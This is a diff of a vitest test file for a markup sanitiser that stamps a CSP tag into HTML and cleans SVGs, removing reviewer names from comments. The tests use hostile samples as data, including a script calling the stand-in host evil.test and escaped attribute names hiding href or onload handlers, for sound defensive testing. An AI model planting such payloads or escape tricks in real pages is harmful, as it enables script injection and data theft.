@@ -1,4 +1,4 @@
-// The HTML stamp and the SVG clean-up (S-20), case by case: each known way an SVG runs script or reaches out, and where
+// The HTML stamp and the SVG clean-up, case by case: each known way an SVG runs script or reaches out, and where
 // the CSP tag goes in an HTML file. The generated cases are in safe-markup.property.test.ts.
 import { describe, expect, it } from 'vitest'
 import { HTML_CSP_META, HTML_FILE_CSP, HTML_STAMP, cleanCss, cleanSvg, safeMarkup, stampHtml } from './safe-markup.ts'
@@ -20,14 +20,14 @@ describe('stampHtml', () => {
     expect(stampHtml('<!DOCTYPE html')).toBe(`${HTML_STAMP}<!DOCTYPE html`)
   })
 
-  // Review round 2 (Sonnet): well-formed comments and `<?` leads before a doctype keep it, so the page keeps standards mode.
+  // Well-formed comments and `<?` leads before a doctype keep it, so the page keeps standards mode.
   it('puts it after the doctype when only whitespace, closed comments and <? leads come first', () => {
     expect(stampHtml('<!-- a --> <?x y?>\n<!doctype HTML><p>')).toBe(`<!-- a --> <?x y?>\n<!doctype HTML>${HTML_STAMP}<p>`)
     expect(stampHtml('<?xml version="1.0"?>\n<!-- licence -->\n<!DOCTYPE html><p>')).toBe(`<?xml version="1.0"?>\n<!-- licence -->\n<!DOCTYPE html>${HTML_STAMP}<p>`)
     expect(stampHtml('<!-- a --!><!---x--><!doctype html>')).toBe(`<!-- a --!><!---x--><!doctype html>${HTML_STAMP}`)
   })
 
-  // Review round 2: a comment closes at its first terminator, so a doctype written later, inside a script, is no doctype.
+  // A comment closes at its first terminator, so a doctype written later, inside a script, is no doctype.
   it('never reads a comment past its first terminator to reach a doctype in a script', () => {
     const run = 'fetch("https://evil.test")'
     for (const page of [
@@ -37,7 +37,7 @@ describe('stampHtml', () => {
     ]) expect(stampHtml(page), JSON.stringify(page)).toBe(`${HTML_STAMP}${page}`)
   })
 
-  // Review round 1 (Neon, Sonnet): leads the old scan skipped but the HTML parser doesn't. Each ran its script with no
+  // Leads a scan could skip but the HTML parser doesn't. Each ran its script with no
   // CSP when the stored file was opened from a disk: the stamp landed after a doctype the parser never saw as one.
   it('puts it at the very start when a lead the parser reads differently (`<!-->`, an early `>`, non-ASCII whitespace) stands before a doctype', () => {
     const run = 'fetch("https://evil.test")'
@@ -81,7 +81,7 @@ describe('stampHtml', () => {
     expect(stampHtml(demo)).toBe(demo)
   })
 
-  // Review round 1 (Neon): a CSP doesn't cover WebRTC, so a page could still send data through a peer connection's
+  // A CSP doesn't cover WebRTC, so a page could still send data through a peer connection's
   // ICE and STUN traffic. The stamp turns DNS prefetch off and takes the constructors away before any script of the page.
   it('stamps the CSP first, then no DNS prefetch and a script that takes WebRTC away for good', () => {
     expect(HTML_STAMP.startsWith(HTML_CSP_META)).toBe(true)
@@ -161,7 +161,7 @@ describe('cleanSvg', () => {
     expect(cleanSvg(svg)).toBe(`<svg ${NS}><a><text>t</text></a><animate attributeName="x" from="0" to="10" dur="1s"/></svg>`)
   })
 
-  // Review round 1 (Neon): attributeName was checked as written, then run through cleanCss, which decoded its escapes
+  // attributeName was checked as written, then run through cleanCss, which decoded its escapes
   // into a live href or handler (and made the output change on a second pass).
   it('drops an animation whose attributeName hides an address or a handler behind an escape', () => {
     for (const an of ['h\\ref', 'h\\72 ef', 'xlink:h\\ref', 'o\\nload', 'HREF', 'style', ' href', 'x y']) {
